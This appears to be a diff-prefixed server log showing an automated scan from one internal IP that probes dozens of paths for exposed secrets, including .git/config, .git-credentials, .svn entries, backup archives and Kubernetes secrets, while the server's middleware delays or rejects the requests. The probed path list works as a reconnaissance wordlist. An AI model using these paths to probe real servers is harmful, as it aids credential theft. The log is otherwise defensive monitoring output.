+[2026-12-09 03:13:43.410] [INFO] [RestApi] GET /api/v1/namespaces/kube-system/secrets [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 200 in 2000ms
+[2026-12-09 03:13:43.424] [INFO] [SessionAuth] GET /api.sql - Request headers dump begin
+[2026-12-09 03:13:43.424] [INFO] [SessionAuth]   User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...
+[2026-12-09 03:13:43.424] [INFO] [SessionAuth] GET /api.sql - Request headers dump end
+[2026-12-09 03:13:43.424] [INFO] [SessionAuth] GET /api.sql from 172.18.0.1 - No token provided, delaying 2000ms before aborting
+[2026-12-09 03:13:43.424] [INFO] [SessionAuth] GET /api.tar.gz - Request headers dump begin
+[2026-12-09 03:13:43.424] [INFO] [SessionAuth]   User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...
+[2026-12-09 03:13:43.424] [INFO] [SessionAuth] GET /api.tar.gz - Request headers dump end
+[2026-12-09 03:13:43.424] [INFO] [SessionAuth] GET /api.tar.gz from 172.18.0.1 - No token provided, delaying 2000ms before aborting
+[2026-12-09 03:13:43.470] [INFO] [RestApi] GET /api/appsettings.json [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 200 in 2000ms
+[2026-12-09 03:13:43.484] [INFO] [SessionAuth] GET /api.tar - Request headers dump begin
+[2026-12-09 03:13:43.485] [INFO] [SessionAuth]   User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...
+[2026-12-09 03:13:43.485] [INFO] [SessionAuth] GET /api.tar - Request headers dump end
+[2026-12-09 03:13:43.485] [INFO] [SessionAuth] GET /api.tar from 172.18.0.1 - No token provided, delaying 2000ms before aborting
+[2026-12-09 03:13:43.527] [INFO] [RestApi] GET /api.wirkungslotse.de.tar.gz [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 200 in 2001ms
+[2026-12-09 03:13:43.527] [INFO] [RestApi] GET /api.wirkungslotse.de.zip [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 200 in 2001ms
+[2026-12-09 03:13:43.529] [INFO] [RestApi] GET /api.wirkungslotse.de.sql [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 200 in 1999ms
+[2026-12-09 03:13:43.537] [INFO] [RestApi] GET /api.wirkungslotse.de.tar [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 200 in 2000ms
+[2026-12-09 03:13:43.541] [INFO] [SessionAuth] GET /api.7z - Request headers dump begin
+[2026-12-09 03:13:43.541] [INFO] [SessionAuth]   User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...
+[2026-12-09 03:13:43.541] [INFO] [SessionAuth] GET /api.7z - Request headers dump end
+[2026-12-09 03:13:43.542] [INFO] [SessionAuth] GET /api.7z from 172.18.0.1 - No token provided, delaying 2000ms before aborting
+[2026-12-09 03:13:43.541] [INFO] [SessionAuth] GET /api.rar - Request headers dump begin
+[2026-12-09 03:13:43.542] [INFO] [SessionAuth]   User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...
+[2026-12-09 03:13:43.542] [INFO] [SessionAuth] GET /api.rar - Request headers dump end
+[2026-12-09 03:13:43.542] [INFO] [SessionAuth] GET /api.rar from 172.18.0.1 - No token provided, delaying 2000ms before aborting
+[2026-12-09 03:13:43.545] [INFO] [SessionAuth] GET /.git/config from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:43.545] [INFO] [RestApi] GET /.git/config [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:43.551] [INFO] [SessionAuth] GET /api/.git/config - Request headers dump begin
+[2026-12-09 03:13:43.551] [INFO] [SessionAuth]   User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...
+[2026-12-09 03:13:43.552] [INFO] [SessionAuth] GET /api/.git/config - Request headers dump end
+[2026-12-09 03:13:43.552] [INFO] [SessionAuth] GET /api/.git/config from 172.18.0.1 - No token provided, delaying 2000ms before aborting
+[2026-12-09 03:13:43.559] [INFO] [SessionAuth] GET /app/.git/config from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:43.559] [INFO] [RestApi] GET /app/.git/config [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:43.573] [INFO] [SessionAuth] GET /www/.git/config from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:43.573] [INFO] [RestApi] GET /www/.git/config [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:43.586] [INFO] [SessionAuth] GET /site/.git/config from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:43.587] [INFO] [RestApi] GET /site/.git/config [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:43.601] [INFO] [SessionAuth] GET /blog/.git/config from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:43.601] [INFO] [RestApi] GET /blog/.git/config [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:43.615] [INFO] [SessionAuth] GET /shop/.git/config from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:43.615] [INFO] [RestApi] GET /shop/.git/config [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:43.629] [INFO] [SessionAuth] GET /dev/.git/config from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:43.629] [INFO] [RestApi] GET /dev/.git/config [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:43.643] [INFO] [SessionAuth] GET /staging/.git/config from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:43.643] [INFO] [RestApi] GET /staging/.git/config [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:43.657] [INFO] [SessionAuth] GET /backend/.git/config from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:43.658] [INFO] [RestApi] GET /backend/.git/config [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:43.672] [INFO] [SessionAuth] GET /frontend/.git/config from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:43.672] [INFO] [RestApi] GET /frontend/.git/config [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:43.686] [INFO] [SessionAuth] GET /admin/.git/config from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:43.687] [INFO] [RestApi] GET /admin/.git/config [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:43.701] [INFO] [SessionAuth] GET /wp/.git/config from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:43.701] [INFO] [RestApi] GET /wp/.git/config [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:43.716] [INFO] [SessionAuth] GET /wordpress/.git/config from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:43.716] [INFO] [RestApi] GET /wordpress/.git/config [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:43.730] [INFO] [SessionAuth] GET /public/.git/config from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:43.730] [INFO] [RestApi] GET /public/.git/config [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:43.746] [INFO] [SessionAuth] GET /web/.git/config from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:43.746] [INFO] [RestApi] GET /web/.git/config [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:43.759] [INFO] [SessionAuth] GET /public_html/.git/config from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:43.760] [INFO] [RestApi] GET /public_html/.git/config [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:43.773] [INFO] [SessionAuth] GET /var/www/.git/config from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:43.774] [INFO] [RestApi] GET /var/www/.git/config [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:43.787] [INFO] [SessionAuth] GET /old/.git/config from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:43.788] [INFO] [RestApi] GET /old/.git/config [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:43.801] [INFO] [SessionAuth] GET /prod/.git/config from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:43.801] [INFO] [RestApi] GET /prod/.git/config [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:43.814] [INFO] [SessionAuth] GET /root/.git/config from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:43.815] [INFO] [RestApi] GET /root/.git/config [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:43.829] [INFO] [SessionAuth] GET /home/user/.git/config from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:43.830] [INFO] [RestApi] GET /home/user/.git/config [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:43.844] [INFO] [SessionAuth] GET /.git/credentials from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:43.845] [INFO] [RestApi] GET /.git/credentials [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:43.859] [INFO] [SessionAuth] GET /api/.git-credentials - Request headers dump begin
+[2026-12-09 03:13:43.859] [INFO] [SessionAuth]   User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...
+[2026-12-09 03:13:43.859] [INFO] [SessionAuth] GET /api/.git-credentials - Request headers dump end
+[2026-12-09 03:13:43.859] [INFO] [SessionAuth] GET /api/.git-credentials from 172.18.0.1 - No token provided, delaying 2000ms before aborting
+[2026-12-09 03:13:44.672] [INFO] [RestApi] GET /api.wirkungslotse.de.rar [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 200 in 2000ms
+[2026-12-09 03:13:44.686] [INFO] [SessionAuth] GET /app/.git-credentials from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:44.686] [INFO] [RestApi] GET /app/.git-credentials [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:44.700] [INFO] [SessionAuth] GET /.git-credentials from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:44.701] [INFO] [RestApi] GET /.git-credentials [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:44.714] [INFO] [SessionAuth] GET /www/.git-credentials from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:44.714] [INFO] [RestApi] GET /www/.git-credentials [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:44.728] [INFO] [SessionAuth] GET /site/.git-credentials from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:44.728] [INFO] [RestApi] GET /site/.git-credentials [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:44.741] [INFO] [SessionAuth] GET /web/.git-credentials from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:44.742] [INFO] [RestApi] GET /web/.git-credentials [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:44.755] [INFO] [SessionAuth] GET /public_html/.git-credentials from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:44.755] [INFO] [RestApi] GET /public_html/.git-credentials [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:44.768] [INFO] [SessionAuth] GET /html/.git-credentials from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:44.769] [INFO] [RestApi] GET /html/.git-credentials [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:44.782] [INFO] [SessionAuth] GET /htdocs/.git-credentials from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:44.782] [INFO] [RestApi] GET /htdocs/.git-credentials [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:44.796] [INFO] [SessionAuth] GET /var/www/.git-credentials from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:44.797] [INFO] [RestApi] GET /var/www/.git-credentials [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:44.810] [INFO] [SessionAuth] GET /var/www/html/.git-credentials from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:44.810] [INFO] [RestApi] GET /var/www/html/.git-credentials [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:44.824] [INFO] [SessionAuth] GET /root/.git-credentials from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:44.824] [INFO] [RestApi] GET /root/.git-credentials [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:44.838] [INFO] [SessionAuth] GET /home/user/.git-credentials from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:44.838] [INFO] [RestApi] GET /home/user/.git-credentials [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:44.852] [INFO] [SessionAuth] GET /backend/.git-credentials from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:44.852] [INFO] [RestApi] GET /backend/.git-credentials [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:44.866] [INFO] [SessionAuth] GET /frontend/.git-credentials from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:44.866] [INFO] [RestApi] GET /frontend/.git-credentials [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:44.880] [INFO] [SessionAuth] GET /staging/.git-credentials from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:44.880] [INFO] [RestApi] GET /staging/.git-credentials [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:44.893] [INFO] [SessionAuth] GET /dev/.git-credentials from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:44.893] [INFO] [RestApi] GET /dev/.git-credentials [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:44.907] [INFO] [SessionAuth] GET /old/.git-credentials from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:44.907] [INFO] [RestApi] GET /old/.git-credentials [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:44.921] [INFO] [SessionAuth] GET /deploy/.git-credentials from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:44.921] [INFO] [RestApi] GET /deploy/.git-credentials [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:44.934] [INFO] [SessionAuth] GET /.git-credentials.old from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:44.935] [INFO] [RestApi] GET /.git-credentials.old [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:44.948] [INFO] [SessionAuth] GET /.git-credentials.bak from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:44.948] [INFO] [RestApi] GET /.git-credentials.bak [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:44.961] [INFO] [SessionAuth] GET /.svn/entries from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:44.962] [INFO] [RestApi] GET /.svn/entries [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:44.975] [INFO] [SessionAuth] GET /api/.svn/entries - Request headers dump begin
+[2026-12-09 03:13:44.975] [INFO] [SessionAuth]   User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...
+[2026-12-09 03:13:44.975] [INFO] [SessionAuth] GET /api/.svn/entries - Request headers dump end
+[2026-12-09 03:13:44.975] [INFO] [SessionAuth] GET /api/.svn/entries from 172.18.0.1 - No token provided, delaying 2000ms before aborting
+[2026-12-09 03:13:45.156] [INFO] [RestApi] GET /api.wirkungslotse.de.7z [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 200 in 2000ms
+[2026-12-09 03:13:45.159] [INFO] [RestApi] GET /api.zip [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 200 in 2001ms
+[2026-12-09 03:13:45.170] [INFO] [SessionAuth] GET /www/.svn/entries from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:45.170] [INFO] [RestApi] GET /www/.svn/entries [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:45.172] [INFO] [SessionAuth] GET /app/.svn/entries from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:45.173] [INFO] [RestApi] GET /app/.svn/entries [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:45.183] [INFO] [SessionAuth] GET /site/.svn/entries from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:45.184] [INFO] [RestApi] GET /site/.svn/entries [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:45.186] [INFO] [SessionAuth] GET /blog/.svn/entries from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:45.186] [INFO] [RestApi] GET /blog/.svn/entries [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:45.197] [INFO] [SessionAuth] GET /web/.svn/entries from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:45.197] [INFO] [RestApi] GET /web/.svn/entries [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:45.200] [INFO] [SessionAuth] GET /dev/.svn/entries from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:45.200] [INFO] [RestApi] GET /dev/.svn/entries [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:45.211] [INFO] [SessionAuth] GET /staging/.svn/entries from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:45.211] [INFO] [RestApi] GET /staging/.svn/entries [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:45.213] [INFO] [SessionAuth] GET /old/.svn/entries from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:45.213] [INFO] [RestApi] GET /old/.svn/entries [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:45.424] [INFO] [RestApi] GET /api.tar.gz [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 200 in 2000ms
+[2026-12-09 03:13:45.424] [INFO] [RestApi] GET /api.sql [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 200 in 2000ms
+[2026-12-09 03:13:45.486] [INFO] [RestApi] GET /api.tar [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 200 in 2001ms
+[2026-12-09 03:13:45.542] [INFO] [RestApi] GET /api.rar [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 200 in 2001ms
+[2026-12-09 03:13:45.542] [INFO] [RestApi] GET /api.7z [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 200 in 2001ms
+[2026-12-09 03:13:45.552] [INFO] [RestApi] GET /api/.git/config [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 200 in 2000ms
+[2026-12-09 03:13:45.860] [INFO] [RestApi] GET /api/.git-credentials [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 200 in 2000ms
+[2026-12-09 03:13:46.975] [INFO] [RestApi] GET /api/.svn/entries [headers=[User-Agent=Mozilla/5.0 (W
